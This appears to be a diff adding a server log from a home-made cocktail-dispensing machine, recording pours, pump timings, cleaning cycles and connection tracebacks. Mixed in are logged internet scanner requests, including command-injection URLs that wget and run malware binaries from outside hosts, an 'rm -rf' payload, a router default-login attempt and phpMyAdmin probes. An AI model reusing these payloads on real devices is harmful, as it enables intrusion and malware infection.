@@ -1,0 +1,1064 @@
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+pan align: 388000.0 -> 335000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.240820646286011
+flow min: 2.6899999999999995, actual : 18
+socket recv FAILED - 192.168.86.1 : 37514
+tilt up done
+Ingredient: vodka, Angle: 587000, Amount: 0.5
+pan align: 335000.0 -> 587000
+pump time: 0.5 - 4.22265625
+existing user: Andrew
+desired time: 4.22265625, actual time: 4.24467396736145
+flow min: 2.6899999999999995, actual : 16
+tilt up done
+Ingredient: white rum, Angle: 623000, Amount: 0.5
+pan align: 587000.0 -> 623000
+pump time: 0.5 - 4.22265625
+socket recv FAILED - 209.107.182.72 : 39402
+desired time: 4.22265625, actual time: 4.244004249572754
+flow min: 2.6899999999999995, actual : 18
+tilt up done
+Ingredient: blue curacao, Angle: 789000, Amount: 0.5
+pan align: 623000.0 -> 789000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.233152151107788
+flow min: 2.6899999999999995, actual : 17
+tilt up done
+actual: 100.67441129684448, target: 100.68140624999998
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 789000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.995316743850708
+flow min: 56.14, actual : 4
+tilt up done
+ingredient empty
+actual: 32.94446611404419, target: 32.88828125
+clean done
+----save ingredients start----
+----save ingredients done----
+socket recv FAILED - 192.168.86.1 : 40802
+existing user:
+socket recv FAILED - 192.168.86.1 : 37680
+socket send failed
+existing user:
+socket recv FAILED - 38.13.15.114 : 50210
+existing user:
+socket recv FAILED - 38.13.15.114 : 50212
+184.105.139.69 - - [03/Sep/2022 23:41:20] "GET / HTTP/1.1" 200 -
+existing user: Eric Phone
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Margarita
+playing default
+pour drink:
+{'lime juice': 0.7, 'simple syrup': 0.7, 'tequila': 2.4, 'triple sec': 1.4}
+outlet: basement
+Ingredient: lime juice, Angle: 477000, Amount: 0.7
+pan align: 495000.0 -> 477000
+pump time: 0.7 - 5.00390625
+desired time: 5.00390625, actual time: 5.045588731765747
+flow min: 6.9659999999999975, actual : 21
+tilt up done
+Ingredient: simple syrup, Angle: 442000, Amount: 0.7
+pan align: 477000.0 -> 442000
+pump time: 0.7 - 5.00390625
+desired time: 5.00390625, actual time: 5.043503999710083
+flow min: 6.9659999999999975, actual : 18
+tilt up done
+Ingredient: tequila, Angle: 335000, Amount: 2.4
+pan align: 442000.0 -> 335000
+pump time: 2.4 - 11.64453125
+desired time: 11.64453125, actual time: 11.671737670898438
+flow min: 43.312, actual : 83
+tilt up done
+Ingredient: triple sec, Angle: 807000, Amount: 1.4
+pan align: 335000.0 -> 807000
+pump time: 1.4 - 7.738281249999999
+existing user: Andrew
+desired time: 7.738281249999999, actual time: 7.771266937255859
+flow min: 21.931999999999995, actual : 49
+tilt up done
+actual: 74.19363808631897, target: 73.95062499999999
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 807000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.991784811019897
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 33.1289381980896, target: 33.06828125
+clean done
+----save ingredients start----
+----save ingredients done----
+----------------------------------------
+Exception happened during processing of request from ('192.168.86.1', 52926)
+----------------------------------------
+Exception happened during processing of request from ('192.168.86.1', 52928)
+Traceback (most recent call last):
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+socket recv FAILED - 192.168.86.1 : 32978
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+----------------------------------------
+socket recv FAILED - 209.107.182.72 : 41798
+184.105.139.121 - - [03/Sep/2022 23:45:21] code 404, message File not found
+184.105.139.121 - - [03/Sep/2022 23:45:21] "GET /favicon.ico HTTP/1.1" 404 -
+existing user: Andrew
+----------------------------------------
+socket recv FAILED - 209.107.182.72 : 41808
+----------------------------------------
+Exception happened during processing of request from ('209.107.182.72', 43108)
+Exception happened during processing of request from ('209.107.182.72', 43110)
+Traceback (most recent call last):
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+----------------------------------------
+existing user: Andrew
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Cosmopolitan
+playing default
+pour drink:
+{'cranberry juice': 1, 'lime juice': 0.5, 'triple sec': 0.5, 'vodka': 1.4}
+outlet: basement
+Ingredient: cranberry juice, Angle: 406000, Amount: 1
+pan align: 495000.0 -> 406000
+pump time: 1 - 6.17578125
+desired time: 6.17578125, actual time: 6.206265449523926
+flow min: 13.379999999999999, actual : 33
+tilt up done
+Ingredient: lime juice, Angle: 477000, Amount: 0.5
+pan align: 406000.0 -> 477000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.240763425827026
+flow min: 2.6899999999999995, actual : 12
+tilt up done
+Ingredient: triple sec, Angle: 807000, Amount: 0.5
+pan align: 477000.0 -> 807000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.238760709762573
+flow min: 2.6899999999999995, actual : 11
+tilt up done
+Ingredient: vodka, Angle: 587000, Amount: 1.4
+pan align: 807000.0 -> 587000
+pump time: 1.4 - 7.738281249999999
+desired time: 7.738281249999999, actual time: 7.781630992889404
+flow min: 21.931999999999995, actual : 48
+tilt up done
+actual: 65.95170044898987, target: 65.69937499999999
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 587000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.992192029953003
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 31.872819662094116, target: 31.94828125
+clean done
+----save ingredients start----
+----save ingredients done----
+----------------------------------------
+Exception happened during processing of request from ('209.107.182.72', 41800)
+----------------------------------------
+socket recv FAILED - 209.107.182.72 : 41802
+Traceback (most recent call last):
+Exception happened during processing of request from ('209.107.182.72', 41798)
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+ConnectionResetError: [Errno 104] Connection reset by peer
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+----------------------------------------
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+existing user:
+socket recv FAILED - 174.242.77.226 : 1041
+existing user:
+existing user: Andrew
+socket recv FAILED - 192.168.86.1 : 50164
+existing user: Eric Phone
+existing user:
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Vodka Cranberry
+playing default
+pour drink:
+{'cranberry juice': 4, 'vodka': 3}
+outlet: basement
+Ingredient: cranberry juice, Angle: 406000, Amount: 4
+pan align: 495000.0 -> 406000
+pump time: 4 - 17.894531249999996
+desired time: 17.894531249999996, actual time: 17.921827793121338
+flow min: 77.52, actual : 118
+tilt up done
+Ingredient: vodka, Angle: 587000, Amount: 3
+pan align: 406000.0 -> 587000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 14.02817702293396
+flow min: 56.14, actual : 97
+tilt up done
+socket recv FAILED - 172.58.221.21 : 19863
+actual: 57.88256216049194, target: 57.80281249999999
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 587000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.991204738616943
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 31.88020944595337, target: 31.94828125
+clean done
+----save ingredients start----
+----save ingredients done----
+----------------------------------------
+Exception happened during processing of request from ('192.168.86.1', 53728)
+----------------------------------------
+Exception happened during processing of request from ('192.168.86.1', 53730)
+Traceback (most recent call last):
+Traceback (most recent call last):
+socket recv FAILED - 192.168.86.1 : 33798
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+ConnectionResetError: [Errno 104] Connection reset by peer
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+----------------------------------------
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+socket recv FAILED - 209.107.182.72 : 47652
+192.241.208.189 - - [04/Sep/2022 00:43:02] "GET / HTTP/1.1" 200 -
+45.61.185.76 - - [04/Sep/2022 00:50:16] "GET / HTTP/1.1" 200 -
+59.187.205.166 - - [04/Sep/2022 00:57:54] code 404, message File not found
+59.187.205.166 - - [04/Sep/2022 00:57:54] "GET /login.cgi?cli=aa%20aa%27;wget%20http://134.195.138.33/.nCKx/zx.mips%20-O%20-%3E%20/tmp/kh;/tmp/kh%20selfrep.
+dlink%27$ HTTP/1.1" 404 -
+34.76.158.233 - - [04/Sep/2022 01:04:00] "GET / HTTP/1.1" 200 -
+existing user: Andrew
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Daiquiri
+playing default
+pour drink:
+{'white rum': 1.5, 'lime juice': 0.8, 'simple syrup': 0.5}
+outlet: basement
+Ingredient: white rum, Angle: 623000, Amount: 1.5
+pan align: 495000.0 -> 623000
+pump time: 1.5 - 8.12890625
+desired time: 8.12890625, actual time: 8.176492929458618
+flow min: 24.07, actual : 51
+tilt up done
+Ingredient: lime juice, Angle: 477000, Amount: 0.8
+pan align: 623000.0 -> 477000
+pump time: 0.8 - 5.39453125
+desired time: 5.39453125, actual time: 5.402197599411011
+flow min: 9.104, actual : 25
+tilt up done
+Ingredient: simple syrup, Angle: 442000, Amount: 0.5
+pan align: 477000.0 -> 442000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.236454010009766
+flow min: 2.6899999999999995, actual : 15
+tilt up done
+actual: 51.63904047012329, target: 51.626093749999995
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 442000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.993722200393677
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 31.855950593948364, target: 31.94828125
+clean done
+----save ingredients start----
+----save ingredients done----
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Sex On The Beach
+playing default
+pour drink:
+{'cranberry juice': 1.4, 'orange juice': 1.4, 'peach schnapps': 0.7, 'vodka': 1.4}
+outlet: basement
+Ingredient: cranberry juice, Angle: 406000, Amount: 1.4
+pan align: 495000.0 -> 406000
+pump time: 1.4 - 7.738281249999999
+desired time: 7.738281249999999, actual time: 7.7759668827056885
+flow min: 21.931999999999995, actual : 42
+tilt up done
+Ingredient: orange juice, Angle: 534000, Amount: 1.4
+pan align: 406000.0 -> 534000
+pump time: 1.4 - 7.738281249999999
+socket recv FAILED - 172.58.216.226 : 31497
+desired time: 7.738281249999999, actual time: 7.781659364700317
+flow min: 21.931999999999995, actual : 37
+tilt up done
+Ingredient: peach schnapps, Angle: 283000, Amount: 0.7
+pan align: 534000.0 -> 283000
+pump time: 0.7 - 5.00390625
+desired time: 5.00390625, actual time: 5.050013542175293
+flow min: 6.9659999999999975, actual : 21
+tilt up done
+Ingredient: vodka, Angle: 587000, Amount: 1.4
+pan align: 283000.0 -> 587000
+pump time: 1.4 - 7.738281249999999
+desired time: 7.738281249999999, actual time: 7.7710652351379395
+flow min: 21.931999999999995, actual : 46
+tilt up done
+actual: 71.94051671028137, target: 71.60874999999999
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 587000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.988799810409546
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 31.873168230056763, target: 31.94828125
+clean done
+----save ingredients start----
+----save ingredients done----
+existing user: Andrew
+socket recv FAILED - 209.107.182.72 : 63506
+socket recv FAILED - 192.168.86.1 : 45948
+existing user: Andrew
+existing user:
+socket recv FAILED - 172.58.219.182 : 39037
+existing user:
+socket recv FAILED - 209.107.190.147 : 21474
+socket recv FAILED - 192.168.86.1 : 50307
+----------------------------------------
+Exception happened during processing of request from ('172.58.219.182', 24764)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+----------------------------------------
+Exception happened during processing of request from ('172.58.219.182', 38487)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+existing user: Andrew
+socket recv FAILED - 209.107.190.147 : 23764
+79.111.37.72 - - [04/Sep/2022 01:55:43] "GET / HTTP/1.1" 200 -
+130.211.236.243 - - [04/Sep/2022 02:00:07] "GET / HTTP/1.1" 200 -
+92.118.39.88 - - [04/Sep/2022 02:02:06] "GET / HTTP/1.1" 200 -
+existing user:
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Blue Daiquiri
+playing default
+pour drink:
+{'white rum': 1, 'lime juice': 1, 'blue curacao': 2}
+outlet: basement
+Ingredient: white rum, Angle: 623000, Amount: 1
+pan align: 495000.0 -> 623000
+pump time: 1 - 6.17578125
+desired time: 6.17578125, actual time: 6.209998846054077
+flow min: 13.379999999999999, actual : 36
+tilt up done
+Ingredient: lime juice, Angle: 477000, Amount: 1
+pan align: 623000.0 -> 477000
+pump time: 1 - 6.17578125
+desired time: 6.17578125, actual time: 6.208853483200073
+flow min: 13.379999999999999, actual : 24
+tilt up done
+Ingredient: blue curacao, Angle: 789000, Amount: 2
+pan align: 477000.0 -> 789000
+pump time: 2 - 10.08203125
+desired time: 10.08203125, actual time: 10.093035697937012
+flow min: 34.76, actual : 67
+tilt up done
+actual: 57.66360569000244, target: 57.43359374999999
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 789000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 13.990494012832642
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 32.93371272087097, target: 32.88828125
+clean done
+----save ingredients start----
+----save ingredients done----
+socket recv FAILED - 192.168.86.1 : 46810
+61.159.161.99 - - [04/Sep/2022 02:28:51] "GET / HTTP/1.1" 200 -
+existing user:
+socket recv FAILED - 192.168.86.1 : 50532
+socket send failed
+185.196.220.70 - - [04/Sep/2022 02:35:22] "GET / HTTP/1.1" 200 -
+64.227.107.37 - - [04/Sep/2022 03:28:45] "GET / HTTP/1.1" 200 -
+existing user:
+socket recv FAILED - 192.168.86.1 : 50942
+192.168.86.1 - - [04/Sep/2022 04:25:05] "GET / HTTP/1.1" 200 -
+192.168.86.1 - - [04/Sep/2022 04:25:05] "GET /styles.css?16 HTTP/1.1" 200 -
+192.168.86.1 - - [04/Sep/2022 04:25:05] "GET /main.js?v=27 HTTP/1.1" 200 -
+new user
+192.168.86.1 - - [04/Sep/2022 04:25:05] "GET /static/icon48.png HTTP/1.1" 200 -
+queue add
+add drink
+{'Eric Special': 'butterfly_effect', 'The Richard': 'butterfly_effect'}
+Cosmopolitan
+playing default
+pour drink:
+{'cranberry juice': 1, 'lime juice': 0.5, 'triple sec': 0.5, 'vodka': 1.4}
+outlet: basement
+Ingredient: cranberry juice, Angle: 406000, Amount: 1
+pan align: 495000.0 -> 406000
+pump time: 1 - 6.17578125
+desired time: 6.17578125, actual time: 6.20995569229126
+flow min: 13.379999999999999, actual : 34
+tilt up done
+Ingredient: lime juice, Angle: 477000, Amount: 0.5
+pan align: 406000.0 -> 477000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.24198055267334
+flow min: 2.6899999999999995, actual : 0
+tilt up done
+ingredient empty
+Ingredient: triple sec, Angle: 807000, Amount: 0.5
+pan align: 477000.0 -> 807000
+pump time: 0.5 - 4.22265625
+desired time: 4.22265625, actual time: 4.236356973648071
+flow min: 2.6899999999999995, actual : 11
+tilt up done
+Ingredient: vodka, Angle: 587000, Amount: 1.4
+pan align: 807000.0 -> 587000
+pump time: 1.4 - 7.738281249999999
+desired time: 7.738281249999999, actual time: 7.778083562850952
+flow min: 21.931999999999995, actual : 44
+tilt up done
+actual: 65.92503261566162, target: 65.69937499999999
+drink done
+waiting for cup remove...
+cup removed
+pour clean:
+{'water': 3}
+outlet: basement
+Ingredient: water, Angle: 495000, Amount: 3
+pan align: 587000.0 -> 495000
+pump time: 3 - 13.98828125
+desired time: 13.98828125, actual time: 14.037445545196533
+flow min: 56.14, actual : 0
+tilt up done
+ingredient empty
+actual: 31.908587217330933, target: 31.94828125
+clean done
+----save ingredients start----
+----save ingredients done----
+socket recv FAILED - 192.168.86.1 : 51306
+193.118.53.210 - - [04/Sep/2022 04:29:01] "GET / HTTP/1.1" 200 -
+existing user:
+socket recv FAILED - 192.168.86.1 : 51465
+143.92.32.156 - - [04/Sep/2022 04:54:43] "GET / HTTP/1.1" 200 -
+185.162.235.116 - - [04/Sep/2022 05:06:43] code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03°.#ó÷²\x0e.\x86Hh7?\x04JMÃ
+\x99\x97´\x18\x07\x98\x91mit,ÆXþ©')
+185.162.235.116 - - [04/Sep/2022 05:06:43] "ü°.#ó÷².Hh7?JMÃ´mit,ÆXþ© â?üÃ°×£·±Uï«hÃÈúx¹í2<l]ÎÚìaÀ,À0À+À/Ì©Ì¨£¢ÌªÀ¯À­À$À(À" 400 -
+185.162.235.116 - - [04/Sep/2022 05:06:43] "GET / HTTP/1.1" 200 -
+185.162.235.116 - - [04/Sep/2022 05:06:43] code 404, message File not found
+185.162.235.116 - - [04/Sep/2022 05:06:43] "GET /WuEL HTTP/1.1" 404 -
+185.162.235.116 - - [04/Sep/2022 05:06:44] code 404, message File not found
+185.162.235.116 - - [04/Sep/2022 05:06:44] "GET /a HTTP/1.1" 404 -
+185.162.235.116 - - [04/Sep/2022 05:06:44] code 404, message File not found
+185.162.235.116 - - [04/Sep/2022 05:06:44] "GET /download/file.ext HTTP/1.1" 404 -
+185.162.235.116 - - [04/Sep/2022 05:06:44] code 404, message File not found
+185.162.235.116 - - [04/Sep/2022 05:06:44] "GET /SiteLoader HTTP/1.1" 404 -
+185.162.235.116 - - [04/Sep/2022 05:06:45] code 404, message File not found
+185.162.235.116 - - [04/Sep/2022 05:06:45] "GET /mPlayer HTTP/1.1" 404 -
+20.164.104.193 - - [04/Sep/2022 05:07:04] code 404, message File not found
+20.164.104.193 - - [04/Sep/2022 05:07:04] "GET /shell?cd+/tmp;rm+-rf+*;wget+0.0.0.0/jaws;sh+/tmp/jaws HTTP/1.1" 404 -
+92.118.39.88 - - [04/Sep/2022 05:14:49] "GET / HTTP/1.1" 200 -
+209.141.43.103 - - [04/Sep/2022 06:56:59] "GET / HTTP/1.1" 200 -
+123.9.85.63 - - [04/Sep/2022 07:23:20] code 404, message File not found
+123.9.85.63 - - [04/Sep/2022 07:23:20] "GET /boaform/admin/formLogin?username=adminisp&psd=adminisp HTTP/1.0" 404 -
+192.241.219.93 - - [04/Sep/2022 09:24:29] code 404, message File not found
+192.241.219.93 - - [04/Sep/2022 09:24:29] "GET /portal/redlion HTTP/1.1" 404 -
+185.196.220.70 - - [04/Sep/2022 09:28:34] "GET / HTTP/1.1" 200 -
+192.241.205.219 - - [04/Sep/2022 09:51:46] code 404, message File not found
+192.241.205.219 - - [04/Sep/2022 09:51:46] "GET /actuator/health HTTP/1.1" 404 -
+existing user:
+socket recv FAILED - 38.13.15.114 : 64468
+existing user:
+socket recv FAILED - 38.13.15.114 : 64473
+existing user:
+socket recv FAILED - 97.46.70.125 : 6387
+162.62.191.231 - - [04/Sep/2022 10:26:55] "GET / HTTP/1.1" 200 -
+209.141.35.128 - - [04/Sep/2022 10:27:19] "GET / HTTP/1.1" 200 -
+205.185.116.25 - - [04/Sep/2022 10:27:20] code 404, message File not found
+205.185.116.25 - - [04/Sep/2022 10:27:20] "GET /favicon.ico HTTP/1.1" 404 -
+205.185.121.69 - - [04/Sep/2022 10:27:20] "GET / HTTP/1.1" 200 -
+205.185.122.184 - - [04/Sep/2022 10:27:21] code 404, message File not found
+205.185.122.184 - - [04/Sep/2022 10:27:21] "GET /favicon.ico HTTP/1.1" 404 -
+192.241.208.108 - - [04/Sep/2022 10:28:59] code 404, message File not found
+192.241.208.108 - - [04/Sep/2022 10:28:59] "GET /hudson HTTP/1.1" 404 -
+222.186.19.235 - - [04/Sep/2022 10:46:03] code 404, message File not found
+222.186.19.235 - - [04/Sep/2022 10:46:03] "GET http://fuwu.sogou.com/404/index.html HTTP/1.1" 404 -
+222.186.19.235 - - [04/Sep/2022 10:46:03] code 404, message File not found
+222.186.19.235 - - [04/Sep/2022 10:46:03] "GET http://fuwu.sogou.com/404/index.html HTTP/1.1" 404 -
+Ç`IMaÏû ;vIôtå*;Ã- [04/Sep/2022 10:46:04] code 400, message Bad request version ('À\x14À')
+222.186.19.235 - 5¬92.118.39.88 - - [04/Sep/2022 11:52:29] "GET / HTTP/1.1" 200 -
+----------------------------------------
+Exception happened during processing of request from ('122.140.186.180', 39445)
+Traceback (most recent call last):
+  File "/usr/lib/python3.7/socketserver.py", line 650, in process_request_thread
+    self.finish_request(request, client_address)
+  File "/usr/lib/python3.7/socketserver.py", line 360, in finish_request
+    self.RequestHandlerClass(request, client_address, self)
+  File "/usr/lib/python3.7/http/server.py", line 646, in __init__
+    super().__init__(*args, **kwargs)
+  File "/usr/lib/python3.7/socketserver.py", line 720, in __init__
+    self.handle()
+  File "/usr/lib/python3.7/http/server.py", line 426, in handle
+    self.handle_one_request()
+  File "/usr/lib/python3.7/http/server.py", line 394, in handle_one_request
+    self.raw_requestline = self.rfile.readline(65537)
+  File "/usr/lib/python3.7/socket.py", line 589, in readinto
+    return self._sock.recv_into(b)
+ConnectionResetError: [Errno 104] Connection reset by peer
+----------------------------------------
+2.57.122.98 - - [04/Sep/2022 12:42:11] "GET / HTTP/1.1" 200 -
+149.5.173.16 - - [04/Sep/2022 13:22:09] code 404, message File not found
+149.5.173.16 - - [04/Sep/2022 13:22:09] "GET /muieblackcat HTTP/1.1" 404 -
+149.5.173.16 - - [04/Sep/2022 13:22:10] code 404, message File not found
+149.5.173.16 - - [04/Sep/2022 13:22:10] "GET //phpMyAdmin/scripts/setup.php HTTP/1.1" 404 -
+149.5.173.16 - - [04/Sep/2022 13:22:10] code 404, message File not found
+149.5.173.16 - - [04/Sep/2022 13:22:10] "GET //phpmyadmin/scripts/setup.php HTTP/1.1" 404 -
+149.5.173.16 - - [04/Sep/2022 13:22:10] code 404, message File not found
+149.5.173.16 - - [04/Sep/2022 13:22:10] "GET //pma/scripts/setup.php HTTP/1.1" 404 -
